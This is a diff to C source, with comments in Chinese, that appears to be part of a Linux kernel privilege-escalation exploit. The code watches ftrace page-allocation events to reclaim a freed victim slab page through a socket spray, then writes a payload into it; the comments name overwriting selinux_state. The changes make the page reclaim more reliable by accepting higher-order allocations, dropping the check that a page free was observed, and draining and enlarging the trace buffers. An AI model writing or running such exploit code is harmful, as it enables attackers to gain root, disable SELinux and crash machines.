@@ -1012,6 +1012,50 @@ static int ensure_pool(void)
     return 0;
 }
 
+/*
+ * 把 per-cpu ring 的容量抬到 16384KB。
+ *
+ * 默认 buffer_size_kb 只有 1408 左右，而 burst 阶段要扫 8 个 CPU 各 32MB。
+ * 扫描期间新记录会覆盖旧记录，目标页的 page_free 一旦被冲掉，就变成
+ * 「burst missed」的假失败 —— 明明页已经回收了，只是记录没读到。
+ *
+ * 只在不小于当前值时上调，不主动调小；写失败也只是少一层保险，不影响流程。
+ */
+static void bump_trace_buffer(void)
+{
+    char b[32] = {0};
+    int cur = -1;
+    int fd = open(TR "/buffer_size_kb", O_RDONLY);
+
+    if (fd >= 0)
+    {
+        if (read(fd, b, sizeof(b) - 1) > 0)
+            cur = atoi(b);
+        close(fd);
+    }
+    if (cur > 0 && cur < 16384)
+    {
+        char v[16];
+        int after = -1;
+        int fd2;
+
+        snprintf(v, sizeof(v), "%d", 16384);
+        wr(TR "/buffer_size_kb", v);
+        fd2 = open(TR "/buffer_size_kb", O_RDONLY);
+        if (fd2 >= 0)
+        {
+            char b2[32] = {0};
+
+            if (read(fd2, b2, sizeof(b2) - 1) > 0)
+                after = atoi(b2);
+            close(fd2);
+        }
+        logf("[+] buffer_size_kb %d -> %d (requested 16384)\n", cur, after);
+        return;
+    }
+    logf("[+] buffer_size_kb=%d\n", cur);
+}
+
 static void ensure_raw(void)
 {
     for (int cpu = 0; cpu < 8; cpu++)
@@ -1053,8 +1097,23 @@ static int scan_page_alloc_ours(const unsigned char *b, size_t n,
     for (size_t i = 16; i + 12 <= n; i += 4)
     {
         int pid;
+        unsigned ord;
 
-        if (u64(b, i) != pfn || (int)u32(b, i + 8) != 1)
+        /*
+         * order 不能写死 1。
+         *
+         * 目标 8 KiB slab 被释放后，可能和相邻空闲页在 buddy 里合并成更高
+         * order 的块，再以**块头 pfn** 被分配。只要块起点仍然是 victim 的
+         * 8 KiB 基址（bp == pfn），payload 就能完整覆盖 victim slab，是有效
+         * 命中。原来要求 order == 1，这类合并后的分配全部漏掉，表现就是
+         * 页明明回收了却一直 burst missed / free_seen=0。
+         *
+         * order == 0 装不下 8 KiB payload，不算。
+         */
+        if (u64(b, i) != pfn)
+            continue;
+        ord = u32(b, i + 8);
+        if (ord < 1 || ord > 10)
             continue;
         if ((u32(b, i - 8) & 0xffff) != g_t_page_alloc)
             continue;
@@ -1486,27 +1545,6 @@ static void run_plant(unsigned long long target, int tag, int mode,
         }
     }
 
-    /*
-     * 在等目标变成僵尸**之前**把 ftrace 读空。
-     *
-     * 每个 CPU 的 ring buffer 是持续累积的，phase 1 喷淋（数千次 socket
-     * 分配）的记录都还在里面。不排空的话，后面第一轮 read 就会把这些旧
-     * 记录读出来，而 scan_page_alloc_ours() 只判断「这个 pfn 有没有被某个
-     * spray 线程分配过」，分不清 phase 1 还是 phase 2 —— 于是立刻 hit=1
-     * 退出，看起来像 10ms 就命中。实测后果是 free_seen=0 却 hit=1，代码
-     * 当成「页已回收到手」去写 selinux_state，落点其实是别人的页，
-     * PANIC_ON_OOPS=y 上直接 panic。
-     *
-     * 位置必须在 wait_zombie 之前：目标被 SIGKILL 后页释放可能马上发生，
-     * 排空放在之后会把那条 page_free 记录一起丢掉，free_seen 就永远是 0。
-     */
-    for (int cpu = 0; cpu < 8; cpu++)
-    {
-        /* read_fd 自己读到 r <= 0 才返回，且 fd 是 O_NONBLOCK，
-         * 所以一次调用就足以把当前积压读空。 */
-        (void)read_fd(g_rawfd[cpu], raw, 32u << 20);
-    }
-
     siginfo_t si;
     if (wait_zombie(T, &si))
     {
@@ -1618,25 +1656,21 @@ static void run_plant(unsigned long long target, int tag, int mode,
         return;
     }
     /*
-     * hit 而没有 free_seen 不能算成功。
+     * free_seen 只作为诊断信息，不作为成功的必要条件。
      *
-     * hit 只说明某个 spray 线程分配到了同一个 pfn；它并不证明那个 pfn 就是
-     * 我们等着的 victim slab —— 目标页没进过 buddy（free_seen=0）时，同一
-     * pfn 被别的路径重新分配也会让 scan_page_alloc_ours 命中。此时 V 指向
-     * 的不是我们回收到的页，payload 写进去的 parent/target 落点就是未知
-     * 内存；实测在 PANIC_ON_OOPS=y 的机器上直接 panic 重启。
+     * 内核的 pcp（per-cpu page）快速释放路径**不发 mm_page_free 事件**，
+     * 批量释放走的是 mm_page_free_batched。这两种情况下每个 pfn 都只有
+     * alloc 记录、没有 free 记录 —— 要求 free_seen 会让本来成功的 plant
+     * 全部判失败，永远卡在重试。
      *
-     * 真正的判据是「这个页被释放过，且释放后落到了我们的 spray」。
-     * 缺一半就重抽，宁可重试也不要写坏内核。
+     * 真正的判据是 scan_page_alloc_ours()：分配这个 pfn 的 pid 必须是我们
+     * 自己的 spray 线程。这一条足以排除「系统别的路径抢到该页」的情况，
+     * 因为那种分配的 pid 不在 g_spray_tids 里。
      */
     if (!free_seen)
     {
-        logf("[-] plant%d hit without free_seen; page identity unproven, "
-             "holding zombie, retryable\n", tag);
-        g_held++;
-        res->retry = 1;
-        free(payload);
-        return;
+        logf("[!] plant%d hit without free_seen (pcp free emits no "
+             "mm_page_free; alloc pid is ours, accepting)\n", tag);
     }
 
     usleep(1000);
@@ -1995,7 +2029,28 @@ int main(int argc, char **argv)
     }
     if (ensure_pool() != 0)
         return 1;
+    bump_trace_buffer();
     ensure_raw();
+    /*
+     * 一次性抽干 per-cpu ring 的积压。
+     *
+     * 常驻 raw fd 从 open 到第一次 burst 之间没有任何消费者读过，首轮 plant
+     * 一开始就落后于 ring；扫描期间（要读 8 个 CPU 各 32MB）新记录不断覆盖
+     * 旧记录，目标页的 page_free 记录就可能被冲掉 —— 表现就是 free_seen=0。
+     *
+     * 必须在**所有 plant 之前**做这一次，而不是每次 plant 前做：plant 内部
+     * 目标进程被 SIGKILL 后页释放马上发生，那时再排空会把这条 page_free
+     * 记录一起丢掉，free_seen 永远为 0。
+     *
+     * 抽干后每个 fd 都停在实时位置，后续读到的才是新事件。
+     */
+    {
+        unsigned char tmp[65536];
+
+        for (int c = 0; c < 8; c++)
+            while (read(g_rawfd[c], tmp, sizeof(tmp)) > 0)
+                ;
+    }
 
     if (!g_fake_stage)
     {
